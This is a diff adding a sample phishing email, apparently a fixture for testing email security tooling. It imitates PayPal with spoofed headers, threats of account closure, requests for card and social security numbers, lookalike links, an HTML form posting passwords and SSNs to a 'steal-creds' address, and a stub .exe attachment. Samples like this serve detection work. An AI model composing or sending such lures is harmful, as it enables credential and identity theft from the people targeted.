@@ -1,0 +1,80 @@
+Return-Path: <bounces@paypa1-support.xyz>
+Received: from mail.paypa1-support.xyz (192.168.44.10) by mx.victim.com
+    with SMTP; Mon, 30 Jun 2025 09:15:00 -0400
+Received: from unknown (10.0.0.5) by mail.paypa1-support.xyz
+    with SMTP; Mon, 30 Jun 2025 09:14:55 -0400
+From: "PayPal Security Team" <security-alert@paypa1-support.xyz>
+Reply-To: phisher-reply@gmail.com
+To: victim@company.com
+Subject: URGENT: Your account has been suspended - Action Required
+Date: Mon, 30 Jun 2025 09:15:00 -0400
+Message-ID: <fake-msg-001@paypa1-support.xyz>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="----=_Part_001"
+Authentication-Results: mx.victim.com; spf=fail; dkim=fail; dmarc=fail
+
+------=_Part_001
+Content-Type: multipart/alternative; boundary="----=_Part_002"
+
+------=_Part_002
+Content-Type: text/plain; charset="UTF-8"
+
+Dear Valued Customer,
+
+We have detected unauthorized access to your PayPal account from an unknown device.
+Your account has been temporarily suspended for your protection.
+
+To restore access, you must verify your identity immediately by clicking the link below:
+
+    http://paypa1-support.xyz/verify?id=3829481&user=victim@company.com
+    https://bit.ly/3xR9fakePayPal
+
+IMPORTANT: If you do not act within 24 hours, your account will be permanently
+closed and legal action may be taken against any outstanding balance.
+
+Please also confirm your credit card information and social security number
+to complete the verification process.
+
+Click here to verify your account: http://192.168.44.2/paypal-verify
+
+For additional security, download the attached form, enable macros, and submit
+your information directly.
+
+Sincerely,
+PayPal Security Team
+Customer Support Department
+Tel: 1-800-FAKE-NUM
+
+------=_Part_002
+Content-Type: text/html; charset="UTF-8"
+
+<html>
+<body>
+<h2>PayPal Account Security Alert</h2>
+<p>Dear Valued Customer,</p>
+<p>We detected <b>unauthorized access</b> to your account.</p>
+<p><a href="http://paypa1-support.xyz/verify?id=3829481&user=victim@company.com">
+Click here to verify your identity immediately</a></p>
+<p><a href="https://bit.ly/3xR9fakePayPal">Alternative verification link</a></p>
+<p><a href="http://192.168.44.2/paypal-verify">Emergency restore link</a></p>
+<p>Failure to act within 24 hours will result in permanent account closure.</p>
+<form action="http://paypa1-support.xyz/steal-creds" method="post">
+<input type="text" name="email" placeholder="Email">
+<input type="password" name="password" placeholder="Password">
+<input type="text" name="ssn" placeholder="SSN">
+<input type="submit" value="Verify Account">
+</form>
+</body>
+</html>
+
+------=_Part_002--
+
+------=_Part_001
+Content-Type: application/octet-stream; name="security-form.exe"
+Content-Disposition: attachment; filename="security-form.exe"
+Content-Transfer-Encoding: base64
+
+TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+AAAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+
+------=_Part_001--
